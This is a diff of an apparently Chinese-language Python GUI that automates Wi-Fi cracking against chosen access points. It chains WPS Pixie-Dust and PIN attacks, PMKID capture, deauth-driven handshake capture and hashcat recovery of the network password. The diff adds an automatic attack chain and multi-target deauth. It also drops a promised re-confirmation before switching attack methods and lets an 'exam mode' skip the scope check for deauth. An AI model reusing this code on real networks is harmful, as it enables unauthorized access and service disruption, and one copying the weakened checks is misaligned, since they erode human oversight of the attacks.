-                # let the human confirm the DIFFERENT method in
-                # the confirm dialog below — never switch silently
-                # to an attack the user did not confirm.
                 if not self._confirm(
                         "PMKID 不可用",
-                        f"{reason2}\n\nPMKID 工具缺失，改走握手 + hashcat？\n"
-                        f"（同一目标、同一信道，下面会重新确认一次）"):
+                        f"{reason2}\n\nPMKID 工具缺失，改走握手 + hashcat？"):
                     self.log("PMKID 不可用，用户未改走握手链。")
                     return
-                self.log(f"PMKID 工具缺失（{reason2}），用户确认改走握手链。")
                 method = "handshake"
-        if not self.parallel.can_start():
-            self._alert("并行已满", "已有 2 个任务在攻击中，请先等一个完成或一键停止。")
-            return
         method_name = {"wps": "WPS", "wps-pin": "WPS -p（已知 PIN）",
-                       "handshake": "握手+hashcat", "pmkid": "PMKID"}[method]
-        # v0.4.11 WPS -p: the known PIN is entered ONLY in a masked
-        # dialog (password-style, shows dots). It is never printed
-        # in the confirm dialog below, never logged, never written
-        # to tasks.db or the audit log.
+                       "handshake": "握手+hashcat", "pmkid": "PMKID",
+                       "auto": "自动链 PMKID→Pixie→默认PIN→握手→PIN暴力"}[method]
         pin = ""
         if method == "wps-pin":
             pin = self._ask_text("WPS -p：已知 PIN",
-                                         "输入已知的 8 位 WPS PIN（只显示圆点）：",
-                                         show="*")
+                                 "输入已知的 8 位 WPS PIN（只显示圆点）：",
+                                 show="*")
             if pin is None:
-                self.log("WPS -p 已取消：未输入 PIN。")
                 return
             try:
                 validate_wps_pin(pin)
             except ValueError as exc:
                 self._alert("PIN 格式不对", str(exc))
                 return
-        if not self._confirm("人工确认", f"确认攻击约定目标？\nSSID：{ap['ssid']}\nBSSID：{ap['bssid']}\n"
-                                  f"信道：{ap['channel']}\n方法：{method_name}\n\n"
-                                  f"范围已校验：{reason}"):
+        backend = self._deauth_backend_var.get()  # main-thread snapshot
+        if not self._confirm(
+                "人工确认",
+                f"确认攻击约定目标？\nSSID：{ap['ssid']}\n"
+                f"BSSID：{ap['bssid']}\n信道：{ap['channel']}\n"
+                f"方法：{method_name}\n\n范围已校验：{reason}"):
             self.log("人工确认取消，未启动。")
             return
-        tid = self.store.create_task(ap["ssid"], ap["bssid"], str(ap["channel"]), method_name)
-        try:
-            self.store.transition(tid, "已发现")
-            self.store.transition(tid, "攻击中")
-        except ValueError:
-            pass
-        # Per-item approval, written to audit BEFORE execution starts
-        # (P0-1 rule: 放行记录先落审计再执行).
+        if not self._prepare_radio_for_attack(method_name):
+            return
+        tid = self.store.create_task(ap["ssid"], ap["bssid"],
+                                     str(ap["channel"]), method_name)
+        if not self._transition_checked(tid, "攻击中"):
+            self._alert("任务状态异常",
+                        f"任务 #{tid} 无法进入攻击中，未启动线程。")
+            self.restore_card(reason="任务状态异常")
+            return
         if not self._audit_event(
                 "批准", action=f"人工确认攻击 #{tid} {method_name}",
                 target=f"{ap['ssid']} {ap['bssid']}",
                 detail_ref=f"信道 {ap['channel']}，范围已校验：{reason}",
                 result="已批准，开始执行"):
+            self._transition_checked(tid, "失败", note="审计写入失败")
+            self._done_reported.add(tid)
+            self.restore_card(reason="审计失败")
             self._audit_fail_closed("攻击批准审计写入")
             return
+        cancel = threading.Event()
+        q = self._ui_queue
+        runner = ChainRunner(
+            log_cb=lambda line: _put_log_bounded(q, line),
+            progress_cb=lambda parsed, t=tid: q.put(
+                ("progress", (t, parsed))),
+            cancel=cancel)
+        if not self.parallel.register(tid, runner, cancel=cancel):
+            self._transition_checked(tid, "失败", note="射频占用")
+            self._done_reported.add(tid)
+            self.restore_card(reason="射频占用")
+            self._alert("射频占用", "已有射频任务在运行。")
+            return
+        self._cancel_events[tid] = cancel
         self._refresh_tasks()
-        thread = threading.Thread(target=self._attack_thread,
-                                  args=(tid, ap, method), kwargs={"pin": pin},
-                                  daemon=True)
-        thread.start()
+        threading.Thread(
+            target=self._attack_thread,
+            args=(tid, ap, method, runner, cancel),
+            kwargs={"pin": pin, "backend": backend},
+            daemon=True, name=f"attack-{tid}").start()
         self.log(f"任务 #{tid} 已入队：{ap['ssid']} {method_name}")
 
-    def _attack_thread(self, tid: int, ap: dict, method: str, pin: str = "") -> None:
-        """Worker thread: channel switch → chain → hashcat. Never touches Tk directly."""
+    def _attack_thread(self, tid, ap, method, runner, cancel,
+                       pin: str = "", backend: str = "aireplay-ng"):
+        """platform-complete-v1 worker: switch -> release NM ->
+        injection gate -> chain -> one task_done; finally
+        unregister + restore. Never touches Tk or the store."""
         q = self._ui_queue
-        if self.demo:
-            for pct in (10, 30, 50, 70):
-                q.put(("progress", (tid, {"progress": float(pct)})))
-                q.put(("log", f"演示：任务 #{tid} {method} 进度 {pct}%（样例，未执行真实攻击）"))
-                time.sleep(0.3)
-            q.put(("task_done", (tid, "失败", "演示模式，未执行真实攻击")))
-            return
-        # Auto channel switch first; fail honestly on wrong channel.
+        outcome = None
         try:
-            ch = int(ap["channel"])
-        except (TypeError, ValueError):
-            ch = 0
-        # getattr defaults keep the worker usable from the old
-        # minimal test doubles (v0.4.8); the real Dashboard always
-        # sets both in __init__ from hardware auto-detection.
-        monitor_iface = getattr(self, "_monitor_iface", "wlan1mon")
-        attack_iface = getattr(self, "_attack_iface", "wlan1")
-        if ch:
-            ok, reason = nic.switch_channel(ch, monitor_iface, attack_iface)
-            q.put(("log", f"换信道 {monitor_iface} → {ch}：{'PASS' if ok else 'FAIL'}（{reason}）"))
-            if not ok:
-                q.put(("task_done", (tid, "失败", f"换信道失败：{reason}")))
+            if self.demo:
+                for pct in (10, 30, 50, 70):
+                    if cancel.wait(0.3):
+                        break
+                    q.put(("progress", (tid, {"progress": float(pct)})))
+                outcome = _outcome("失败", "演示模式，未执行真实攻击",
+                                   "failed", tid=tid)
                 return
-        runner = ChainRunner(
-            # v0.4.12: reaver prints the PIN/PSK in its own output
-            # lines, so BOTH WPS paths (Pixie and -p) feed the log
-            # callback through the redactor. The parser still sees
-            # the raw line (ChainRunner calls log_cb and parser
-            # separately), so credential extraction is unaffected.
-            log_cb=(lambda line: _put_log_bounded(q, redact_reaver_line(line)))
-            if method in ("wps", "wps-pin")
-            else (lambda line: _put_log_bounded(q, line)),
-            progress_cb=lambda p: q.put(("progress", (tid, p))))
-        if not self.parallel.register(tid, runner):
-            q.put(("task_done", (tid, "失败", "并行已满")))
-            return
-        try:
-            if method == "wps":
-                self._run_wps(tid, ap, runner, q)
+            try:
+                ch = int(ap["channel"])
+            except (TypeError, ValueError):
+                ch = 0
+            if not ch:
+                outcome = _outcome("失败", "信道无效", "failed", tid=tid)
+                return
+            ok, why = nic.switch_channel(ch, self._monitor_iface,
+                                         self._attack_iface)
+            q.put(("log", f"换信道 {self._monitor_iface} → {ch}："
+                          f"{'PASS' if ok else 'FAIL'}（{why}）"))
+            if cancel.is_set():
+                outcome = _outcome("失败", "任务被取消", "cancelled",
+                                   tid=tid)
+                return
+            if not ok:
+                outcome = _outcome("失败", f"换信道失败：{why}",
+                                   "failed", tid=tid)
+                return
+            if not self._release_card_from_nm(q=q, cancel=cancel):
+                outcome = _outcome("失败", "交出 NetworkManager 管理失败",
+                                   "failed", tid=tid)
+                return
+            if not self._injection_gate(tid, q, ap, cancel):
+                outcome = _outcome(
+                    "失败",
+                    "注入不通或被取消，未跑攻击链（见注入测试日志）",
+                    "cancelled" if cancel.is_set() else "failed",
+                    tid=tid)
+                return
+            if method == "auto":
+                outcome = self._run_auto(tid, ap, runner, q,
+                                         cancel=cancel,
+                                         backend=backend)
+            elif method == "wps":
+                outcome = self._run_wps(tid, ap, runner, q,
+                                        cancel=cancel)
             elif method == "wps-pin":
-                self._run_wps_pin(tid, ap, runner, q, pin)
+                outcome = self._run_wps_pin(tid, ap, runner, q, pin,
+                                            cancel=cancel)
             elif method == "pmkid":
-                self._run_pmkid(tid, ap, runner, q)
+                outcome = self._run_pmkid(tid, ap, runner, q,
+                                          cancel=cancel)
             else:
-                self._run_handshake(tid, ap, runner, q)
-        except Exception as exc:  # v0.4.8: a thread crash must never
-            # leave a task stuck at 攻击中 with no outcome (Kali
-            # 2026-11-24 09:09: the handshake thread died on a
-            # cross-thread SQLite error and the task sat 20 min).
+                outcome = self._run_handshake(
+                    tid, ap, runner, q, cancel=cancel, backend=backend)
+        except Exception as exc:
             q.put(("log", f"任务 #{tid} 异常：{exc!r}"))
-            q.put(("task_done", (tid, "失败", f"任务异常：{exc}")))
+            outcome = _outcome("失败", f"任务异常：{exc}",
+                               "exception", tid=tid)
         finally:
+            if outcome is None:
+                outcome = _outcome("失败", "任务被取消", "cancelled",
+                                   tid=tid)
+            q.put(("task_done", outcome))
             self.parallel.unregister(tid)
+            self._cancel_events.pop(tid, None)
+            self.restore_card(reason="任务结束")
 
-    def _run_wps_pin(self, tid: int, ap: dict, runner: ChainRunner,
-                     q: queue.Queue, pin: str) -> None:
-        """WPS -p: known PIN -> PSK (v0.4.11).
-
-        Proven manually on asus3000 (Kali 2026-11-24): full M1-M7,
-        'Pin cracked in 33 seconds', WPA PSK retrieved — while
-        Pixie-Dust failed four times on the same AP. Runs
-        `reaver -p <PIN>` (no -K 1, no Pixie). The PIN and the PSK
-        never reach the log queue, the audit log, or tasks.db:
-        every reaver line is redacted before the log callback, the
-        task note carries no PIN/PSK, and the PSK lives only in
-        memory (self._cracked_psk) for the task-detail dialog.
-        """
-        parser = parse_reaver_line
-        # The runner was built in _attack_thread with a redacting
-        # log callback for wps-pin — use it, not a second runner:
-        # the registered runner is the one one-click stop kills.
+    def _run_wps_pin(self, tid, ap, runner, q, pin, cancel=None):
         res = runner.run(
             wps_pin_command(ap["bssid"], str(ap["channel"]), pin,
                             iface=self._monitor_iface),
-            timeout_s=900, parser=parser)
-        parsed = res["parsed"]
-        if parsed.get("psk"):
-            self._cracked_psk[tid] = parsed["psk"]
-            self.store.update_progress(tid, progress=100.0,
-                                       wps_status="WPS -p 已破解")
-            q.put(("task_done", (tid, "已破解", "WPS -p 已破解：PSK 仅任务详情可见")))
-        elif parsed.get("locked_hint"):
-            q.put(("task_done", (tid, "失败", "WPS 已锁定：改走握手 + hashcat")))
-        elif res["timed_out"]:
-            q.put(("task_done", (tid, "失败", "WPS -p 超时被停止")))
-        else:
-            q.put(("task_done", (tid, "失败", "WPS -p 未破解：看日志原文")))
+            timeout_s=900, parser=parse_reaver_line)
+        return self._wps_outcome(tid, q, res["parsed"], res, "WPS -p")
 
-    def _run_wps(self, tid: int, ap: dict, runner: ChainRunner, q: queue.Queue) -> None:
-        """Pixie-Dust WPS (v0.4.12: PIN leak fixed).
+    def _run_wps(self, tid, ap, runner, q, cancel=None):
+        res = runner.run(
+            wps_command(ap["bssid"], str(ap["channel"]),
+                        iface=self._monitor_iface),
+            timeout_s=900, parser=parse_reaver_line)
+        return self._wps_outcome(tid, q, res["parsed"], res, "WPS")
 
-        The recovered PIN is NEVER persisted: it used to be written
-        into tasks.db twice (tasks.wps_status AND the task_done note
-        -> task_events.note, which the report also renders), so a
-        Pixie success leaked the PIN to disk. Now both carry only
-        the redacted marker "PIN: ***". The recovered PSK, if any,
-        lives only in memory (self._cracked_psk) for the task-detail
-        dialog, exactly like the -p path.
-        """
-        parser = parse_reaver_line
-        res = runner.run(wps_command(ap["bssid"], str(ap["channel"]),
-                                     iface=self._monitor_iface),
-                         timeout_s=900, parser=parser)
-        parsed = res["parsed"]
-        if parsed.get("pin"):
-            if parsed.get("psk"):
-                self._cracked_psk[tid] = parsed["psk"]
-            self.store.update_progress(tid, progress=100.0,
-                                       wps_status="WPS 已破解（PIN: ***）")
-            q.put(("task_done", (tid, "已破解", "WPS 已破解（PIN: ***）")))
-        elif parsed.get("locked_hint"):
-            q.put(("task_done", (tid, "失败", "WPS 已锁定：改走握手 + hashcat")))
-        elif res["timed_out"]:
-            q.put(("task_done", (tid, "失败", "WPS 超时被停止")))
-        else:
-            q.put(("task_done", (tid, "失败", "WPS 未破解：看日志原文")))
-
-    def _run_hashcat(self, tid: int, hc22000: str, runner: ChainRunner,
-                     q: queue.Queue, label: str) -> bool:
-        """Shared hashcat step for the handshake and PMKID chains.
-
-        The two chains used to duplicate this block (same 1800 s
-        run, same Recovered/Exhausted checks) with different notes
-        — duplication is how one chain's fix never reaches the
-        other. Both call this now. Returns True if cracked.
-
-        Outcome rules (all distinct — the old code collapsed
-        timeout / tool error / genuinely-not-in-wordlist into one
-        'hashcat 未破解：看日志原文'):
-          - wordlist missing -> fail at once, never run hashcat;
-          - Recovered > 0, a cracked `WPA*...:password` line, or
-            Status Cracked -> 已破解; the PSK is recovered from the
-            live output, or — when the potfile already held the
-            crack and hashcat prints no cracked line — via
-            `hashcat --show` on a throwaway runner whose log
-            callback DISCARDS every line (--show output holds the
-            PSK and must never reach the GUI log). The PSK lives
-            only in memory (self._cracked_psk) for the task-detail
-            dialog, exactly like the WPS paths; the task note is
-            generic and carries no PSK;
-          - timeout -> '超时被停止'; non-zero rc -> '失败（rc=…）';
-          - Exhausted 0/1 -> '密码不在 sage.policy.txt'.
-        The hashcat run itself goes through ChainRunner (select
-        read loop + DEVNULL stdin) with the GUI's bounded log
-        callback, so the 2000-line log cap and the timeout both
-        apply to it like any other chain step.
-        """
+    def _run_hashcat(self, tid, hc22000, runner, q, label,
+                     cancel=None):
+        """platform-complete-v1: exhausted (rc=1) checked before
+        generic rc failure; --show registered + discarded log;
+        structured outcome, hash_exhausted does not end auto."""
         if not os.path.exists(WORDLIST):
-            q.put(("task_done", (tid, "失败",
-                                 "词表缺失：~/sage.policy.txt 不存在，无法跑 hashcat")))
-            return False
-        res = runner.run(hashcat_command(hc22000), timeout_s=1800,
-                         parser=parse_hashcat_line)
+            return _outcome("失败", "词表缺失：~/sage.policy.txt 不存在",
+                            "hash_exhausted", tid=tid)
+        res = runner.run(
+            hashcat_command(hc22000, session=f"vizcrack-{tid}"),
+            timeout_s=1800, parser=parse_hashcat_line)
         parsed = res["parsed"]
         recovered = parsed.get("recovered") or (0, 0)
         cracked = (bool(parsed.get("psk")) or recovered[0] > 0
@@ -1823,164 +2833,352 @@ class Dashboard:
         if cracked:
             psk = parsed.get("psk")
             if not psk:
+                show = ChainRunner(log_cb=lambda line: None,
+                                   cancel=cancel)
+                self.parallel.attach(tid, show)
                 try:
-                    show = ChainRunner(log_cb=lambda line: None)
                     show_res = show.run(hashcat_show_command(hc22000),
                                         timeout_s=60,
                                         parser=parse_hashcat_line)
                     psk = show_res["parsed"].get("psk")
-                except Exception as exc:  # hashcat missing etc.:
-                    # --show is only retrieval; the crack itself
-                    # still stands without it.
+                except Exception as exc:
                     q.put(("log", f"hashcat --show 未取回 PSK：{exc!r}"))
+                finally:
+                    self.parallel.detach(tid, show)
             if psk:
-                self._cracked_psk[tid] = psk
-            self.store.update_progress(tid, progress=100.0)
-            q.put(("task_done", (tid, "已破解",
-                                 f"{label} 已破解：PSK 仅任务详情可见")))
-            return True
-        if res["timed_out"]:
-            q.put(("task_done", (tid, "失败", f"{label} 超时被停止")))
-            return False
-        rc = res.get("rc")
-        if rc is not None and rc != 0:
-            q.put(("task_done", (tid, "失败",
-                                 f"{label} 失败（rc={rc}）：看日志原文")))
-            return False
+                q.put(("psk", (tid, psk)))
+            q.put(("task_field", (tid, {"progress": 100.0})))
+            return _outcome("已破解",
+                            f"{label} 已破解：PSK 仅任务详情可见",
+                            "cracked", tid=tid)
+        if res.get("stopped"):
+            return _outcome("失败", f"{label} 被取消", "cancelled",
+                            tid=tid)
         if parsed.get("exhausted"):
-            q.put(("task_done", (tid, "失败",
-                                 "密码不在 sage.policy.txt：不要重跑 rockyou")))
-            return False
-        q.put(("task_done", (tid, "失败", f"{label} 未破解：看日志原文")))
-        return False
+            return _outcome(
+                "失败", "密码不在 sage.policy.txt：不要重跑 rockyou",
+                "hash_exhausted", tid=tid)
+        if res.get("timed_out"):
+            return _outcome("失败", f"{label} 超时", "timeout", tid=tid)
+        rc = res.get("rc")
+        if rc not in (None, 0):
+            return _outcome("失败", f"{label} 失败（rc={rc}）：看日志原文",
+                            "failed", tid=tid)
+        return _outcome("失败", f"{label} 未破解：看日志原文",
+                        "failed", tid=tid)
 
-    def _run_handshake(self, tid: int, ap: dict, runner: ChainRunner, q: queue.Queue) -> None:
-        prefix = f"/tmp/vizcrack-{tid}"
-        # 1) capture (pcap: the chain needs a .cap, csv-only writes none)
-        runner.run(handshake_capture_command(str(ap["channel"]), prefix,
-                                             iface=self._monitor_iface), timeout_s=45)
-        # 2) deauth broadcast to stir a handshake
-        runner.run(deauth_command(ap["bssid"], iface=self._monitor_iface), timeout_s=30)
-        # 3) capture again AFTER the deauth, on its own prefix: airodump
-        # never overwrites an existing dump, so reusing `prefix` would
-        # write -02.cap while the code below reads -01.cap (v0.4.3
-        # live-scan bug, same class). The handshake can only be in
-        # the post-deauth capture; fall back to the pre-deauth one.
-        post_prefix = prefix + "-post"
-        runner.run(handshake_capture_command(str(ap["channel"]), post_prefix,
-                                             iface=self._monitor_iface), timeout_s=30)
-        # Newest cap per prefix (see newest_cap): airodump bumps
-        # -01 -> -02 -> -03 when a same-prefix file already exists,
-        # so hardcoding -01.cap misses on repeat runs of one task id.
-        cap = newest_cap(post_prefix) or newest_cap(prefix)
+    def _task_tmp_dir(self, tid, kind):
+        """platform-complete-v1: unique tmp dir per run."""
+        return tempfile.mkdtemp(prefix=f"vizcrack-{kind}-{tid}-")
+
+    def _copy_evidence(self, tid, path, q):
+        """platform-complete-v1: copy hash evidence into reports."""
+        try:
+            dest_dir = os.path.join(self._base_dir, "reports",
+                                    f"task-{tid}")
+            os.makedirs(dest_dir, exist_ok=True)
+            dest = os.path.join(dest_dir, os.path.basename(path))
+            shutil.copy2(path, dest)
+            q.put(("log", f"证据文件已复制：{dest}"))
+            return dest
+        except OSError as exc:
+            q.put(("log", f"证据复制失败：{exc!r}，仍用 {path}"))
+            return path
+
+    def _run_handshake(self, tid, ap, runner, q, window_s=90,
+                       cancel=None, backend="aireplay-ng"):
+        cancel = cancel or threading.Event()
+        work = self._task_tmp_dir(tid, "hs")
+        prefix = os.path.join(work, "capture")
+        try:
+            backend, note = resolve_deauth_backend(backend)
+        except ValueError as exc:
+            return _outcome("失败", f"deauth 被拒：{exc}", "failed",
+                            tid=tid)
+        q.put(("log", f"deauth 后端：{backend}（{note}）"))
+        clients_file = None
+        deauth_cmds = deauth_commands(
+            backend, ap["bssid"], str(ap["channel"]),
+            iface=self._monitor_iface)
+
+        def _deauth_during_capture():
+            side = ChainRunner(
+                log_cb=lambda line: _put_log_bounded(q, line),
+                cancel=cancel)
+            self.parallel.attach(tid, side)
+            try:
+                elapsed = 0
+                for at in (5, 60, 120):
+                    if at >= window_s:
+                        break
+                    if cancel.wait(at - elapsed):
+                        return
+                    elapsed = at
+                    for cmd in deauth_cmds:
+                        if cancel.is_set():
+                            return
+                        q.put(("log", "抓包进行中发送 deauth，逼客户端重连…"))
+                        side.run(cmd, timeout_s=30)
+            except Exception as exc:
+                q.put(("log", f"deauth 线程异常：{exc!r}"))
+            finally:
+                self.parallel.detach(tid, side)
+
+        side_thread = threading.Thread(
+            target=_deauth_during_capture, daemon=True,
+            name=f"deauth-{tid}")
+        side_thread.start()
+        q.put(("log", f"握手抓包开始：{ap['ssid']} {ap['bssid']} "
+                      f"信道 {ap['channel']}，窗口 {window_s} 秒。"))
+        saved_log_cb = runner.log_cb
+        runner.log_cb = lambda line: None
+        try:
+            cap_res = runner.run(
+                handshake_capture_command(
+                    str(ap["channel"]), prefix,
+                    iface=self._monitor_iface, bssid=ap["bssid"]),
+                timeout_s=window_s)
+        finally:
+            runner.log_cb = saved_log_cb
+            side_thread.join(timeout=35)
+        if cap_res.get("stopped") or cancel.is_set():
+            return _outcome("失败", "握手抓包被取消", "cancelled",
+                            tid=tid)
+        cap = newest_cap(prefix)
         hc22000 = prefix + ".hc22000"
-        # Stale-output rule (see _remove_stale_file): a previous
-        # run's .hc22000 must never stand in for this run. The old
-        # code only checked 'exists' after the convert, so a failed
-        # capture + a stale file silently ran hashcat on the WRONG
-        # handshake and could report a stale crack as this task's.
-        _remove_stale_file(hc22000)
+        if not _remove_stale_file(hc22000):
+            q.put(("log", f"警告：旧文件删不掉 {hc22000}，结果可能受污染。"))
         if not cap:
-            q.put(("task_done", (tid, "失败", "未抓到握手：确认客户端在线且有流量，重新 deauth 后再抓一次")))
-            return
-        self.store.update_progress(tid, handshake_file=cap)
+            return _outcome(
+                "失败",
+                "未抓到握手：确认客户端在线且有流量，重新 deauth 后再抓一次",
+                "failed", tid=tid)
+        q.put(("task_field", (tid, {"handshake_file": cap})))
         if not shutil.which("hcxpcapngtool"):
-            q.put(("task_done", (tid, "失败", "未装 hcxpcapngtool：无法把 .cap 转 .hc22000")))
-            return
+            return _outcome("失败", "未装 hcxpcapngtool", "failed",
+                            tid=tid)
         conv = runner.run(hcxpcapngtool_convert_command(cap, hc22000),
                           timeout_s=60)
-        if conv["timed_out"]:
-            q.put(("task_done", (tid, "失败", "转换超时被停止：.cap 转 .hc22000 未完成")))
-            return
+        if conv.get("stopped"):
+            return _outcome("失败", "转换被取消", "cancelled", tid=tid)
+        if conv.get("timed_out"):
+            return _outcome("失败", "转换超时", "timeout", tid=tid)
         if conv.get("rc") not in (None, 0):
-            q.put(("task_done", (tid, "失败", f"转换失败（rc={conv['rc']}）：看日志原文")))
-            return
+            return _outcome("失败", f"转换失败（rc={conv['rc']}）",
+                            "failed", tid=tid)
         if not os.path.exists(hc22000):
-            q.put(("task_done", (tid, "失败", "转换失败：.cap 里无有效握手，hcxpcapngtool 未产出 .hc22000")))
-            return
-        self.store.update_progress(tid, handshake_file=hc22000)
-        check = validate_handshake_file(hc22000)
+            return _outcome("失败", "转换失败：.cap 里无有效握手",
+                            "failed", tid=tid)
+        check = validate_handshake_file(hc22000, bssid=ap["bssid"])
         q.put(("log", f"握手校验：{check['reason']}（{check['tool']}）"))
         if check["checked"] and not check.get("has_handshake"):
-            q.put(("task_done", (tid, "失败", "握手校验失败：文件无有效握手")))
-            return
-        self._run_hashcat(tid, hc22000, runner, q, "hashcat")
+            return _outcome("失败", f"握手校验失败：{check['reason']}",
+                            "failed", tid=tid)
+        saved = self._copy_evidence(tid, hc22000, q)
+        q.put(("task_field", (tid, {"handshake_file": saved})))
+        return self._run_hashcat(tid, hc22000, runner, q, "hashcat",
+                                 cancel=cancel)
 
-    def _run_pmkid(self, tid: int, ap: dict, runner: ChainRunner, q: queue.Queue) -> None:
-        # Fail fast if the tools vanished after _start_attack
-        # checked them (the button is disabled then, but this is
-        # the net for a direct/queued call): never run a capture
-        # whose convert step cannot exist.
+    def _restore_after_pmkid(self, q, ap, cancel) -> bool:
+        """platform-complete-v1: physical card monitor->managed,
+        rebuild virtual monitor, bounce, switch, release NM."""
+        ok = True
+        for res in nic.run_commands(
+                nic.restore_physical_commands(self._attack_iface),
+                timeout=15):
+            if res.get("rc") != 0:
+                ok = False
+            q.put(("log", f"PMKID 后恢复物理卡：{' '.join(res['cmd'])} "
+                          f"→ rc={res.get('rc')}"))
+        if cancel is not None and cancel.is_set():
+            return False
+        if not self._ensure_radio_worker(q, ap.get("channel", 6)):
+            return False
+        if not self._release_card_from_nm(q=q, cancel=cancel):
+            return False
+        return ok
+
+    def _run_pmkid(self, tid, ap, runner, q, cancel=None):
+        cancel = cancel or threading.Event()
         ok, reason = pmkid_tools_present()
         if not ok:
-            q.put(("task_done", (tid, "失败", f"PMKID 工具缺失：{reason}，改走握手链")))
-            return
-        prefix = f"/tmp/vizcrack-pmkid-{tid}"
+            return _outcome("失败", f"PMKID 工具缺失：{reason}",
+                            "failed", tid=tid)
+        work = self._task_tmp_dir(tid, "pmkid")
+        prefix = os.path.join(work, "pmkid")
         pcapng = prefix + ".pcapng"
         hc22000 = prefix + ".hc22000"
-        # Same stale-output rule as the handshake chain: a previous
-        # run's .pcapng/.hc22000 must never stand in for this run's
-        # capture when the new capture fails.
-        _remove_stale_file(pcapng)
-        _remove_stale_file(hc22000)
-        # hcxdumptool takes the PHYSICAL card (see PMKID_IFACE in
-        # chains.py): it enables monitor mode itself via ioctl()
-        # and upstream warns against logical/virtual monitor
-        # interfaces such as wlan1mon. The old code passed the
-        # monitor interface, which hcxdumptool explicitly does not
-        # support. Note: hcxdumptool leaves the card in monitor
-        # mode — restore it from the NIC panel afterwards, as after
-        # any monitor-mode use.
+        filter_file = os.path.join(work, "filter.txt")
+        with open(filter_file, "w", encoding="utf-8") as fh:
+            fh.write(ap["bssid"].upper() + "\n")
         attack_iface = getattr(self, "_attack_iface", "wlan1")
-        # Capture runs until the timeout kills it (like airodump):
-        # timed_out here is the normal end of capture, not a failure.
-        runner.run(pmkid_capture_command(str(ap["channel"]), prefix,
-                                         iface=attack_iface), timeout_s=120)
-        if not os.path.exists(pcapng):
-            q.put(("task_done", (tid, "失败", "PMKID 未抓到包：确认目标在线")))
-            return
-        conv = runner.run(pmkid_convert_command(pcapng, hc22000), timeout_s=60)
-        if conv["timed_out"]:
-            q.put(("task_done", (tid, "失败", "PMKID 转换超时被停止")))
-            return
+        cap_res = None
+        try:
+            cap_res = runner.run(
+                pmkid_capture_command(str(ap["channel"]), prefix,
+                                      iface=attack_iface,
+                                      filter_file=filter_file),
+                timeout_s=120)
+        finally:
+            # platform-complete-v1: always restore the physical
+            # card, even on cancel/exception.
+            restored = self._restore_after_pmkid(q, ap, cancel)
+            if not restored:
+                q.put(("log", "警告：PMKID 后射频恢复未完全成功，"
+                              "下一步会复查。"))
+        if cap_res.get("stopped") or cancel.is_set():
+            return _outcome("失败", "PMKID 被取消", "cancelled",
+                            tid=tid)
+        # timed_out is the normal end of capture; other rc is not.
+        if not cap_res.get("timed_out") and \
+                cap_res.get("rc") not in (None, 0, -15):
+            return _outcome(
+                "失败",
+                f"PMKID 抓包失败（rc={cap_res.get('rc')}）：看日志原文",
+                "failed", tid=tid)
+        if not os.path.exists(pcapng) or os.path.getsize(pcapng) == 0:
+            q.put(("log", f"PMKID 结果：未抓到包（{pcapng}）"))
+            return _outcome("失败", "PMKID 未抓到包：确认目标在线",
+                            "failed", tid=tid)
+        q.put(("log", f"PMKID 结果：抓到包（{pcapng}，"
+                      f"{os.path.getsize(pcapng)} 字节），转 .hc22000"))
+        if not _remove_stale_file(hc22000):
+            q.put(("log", f"警告：旧文件删不掉 {hc22000}。"))
+        conv = runner.run(pmkid_convert_command(pcapng, hc22000),
+                          timeout_s=60)
+        if conv.get("stopped"):
+            return _outcome("失败", "PMKID 转换被取消", "cancelled",
+                            tid=tid)
+        if conv.get("timed_out"):
+            return _outcome("失败", "PMKID 转换超时", "timeout",
+                            tid=tid)
         if conv.get("rc") not in (None, 0):
-            q.put(("task_done", (tid, "失败", f"PMKID 转换失败（rc={conv['rc']}）：看日志原文")))
-            return
+            return _outcome("失败",
+                            f"PMKID 转换失败（rc={conv['rc']}）",
+                            "failed", tid=tid)
         if not os.path.exists(hc22000):
-            q.put(("task_done", (tid, "失败", "PMKID 转换失败：无有效 PMKID")))
-            return
-        self.store.update_progress(tid, handshake_file=hc22000)
-        check = validate_handshake_file(hc22000)
-        q.put(("log", f"PMKID 握手校验：{check['reason']}（{check['tool']}）"))
+            return _outcome("失败", "PMKID 转换失败：无有效 PMKID",
+                            "failed", tid=tid)
+        check = validate_handshake_file(hc22000, bssid=ap["bssid"])
+        q.put(("log", f"PMKID 校验：{check['reason']}"))
         if check["checked"] and not check.get("has_handshake"):
-            q.put(("task_done", (tid, "失败", "PMKID 校验失败：文件无有效 PMKID/握手")))
-            return
-        self._run_hashcat(tid, hc22000, runner, q, "PMKID hashcat")
+            return _outcome("失败", f"PMKID 校验失败：{check['reason']}",
+                            "failed", tid=tid)
+        saved = self._copy_evidence(tid, hc22000, q)
+        q.put(("task_field", (tid, {"handshake_file": saved})))
+        return self._run_hashcat(tid, hc22000, runner, q,
+                                 "PMKID hashcat", cancel=cancel)
 
-    def _deauth_selected_station(self) -> None:
+    def _selected_stations(self) -> list[dict]:
+        """设备树里选中的全部设备（树允许多选）。单选时只有一个。"""
+        out: list[dict] = []
+        for iid in self.dev_tree.selection():
+            vals = self.dev_tree.item(iid, "values")
+            if not vals:
+                continue
+            for st in self.stations:
+                if st["mac"] == vals[0]:
+                    out.append(st)
+                    break
+            else:
+                out.append({"mac": vals[0], "bssid": vals[4]})
+        return out
+
+    def _deauth_targets(self, stations) -> None:
+        """platform-complete-v1: manual deauth on a registered
+        worker, radio mutex, channel switch first, rc reported."""
         allowed, gate_reason = self._gate_active_action("deauth")
         if not allowed:
             self.log(f"主动动作被拒：{gate_reason}")
             self._alert("主动动作被拒", gate_reason)
             return
-        st = self._selected_station()
-        if not st:
-            self._alert("未选设备", "请先在连接设备列表里点选一个设备。")
+        if self._radio_busy_refuse("手动 deauth"):
             return
         ap = self._selected_ap()
-        bssid = st.get("bssid") or (ap["bssid"] if ap else "")
-        ok, reason = self.scope.check(bssid=bssid)
-        if not ok:
-            self.log(f"越界拒绝：{reason}，未执行 deauth。")
-            self._alert("越界拒绝", reason)
+        ap = dict(ap) if ap else None
+        if stations:
+            bssid = stations[0].get("bssid") or (ap["bssid"] if ap else "")
+        else:
+            bssid = ap["bssid"] if ap else ""
+        if not bssid:
+            self._alert("未选目标", "请先在 AP 列表里点选一个目标。")
             return
+        if not self._exam_mode():
+            ok, reason = self.scope.check(bssid=bssid)
+            if not ok:
+                self.log(f"越界拒绝：{reason}，未执行 deauth。")
+                self._alert("越界拒绝", reason)
+                return
         if self.demo:
-            self.log(f"演示：对设备 {st['mac']} deauth（样例，未执行）。")
+            self.log("演示：deauth 样例，未执行。")
             return
-        cmd = deauth_station_command(bssid, st["mac"], iface=self._monitor_iface)
-        self.log(f"对选中设备 deauth：{' '.join(cmd)}")
-        runner = ChainRunner(log_cb=self.log)
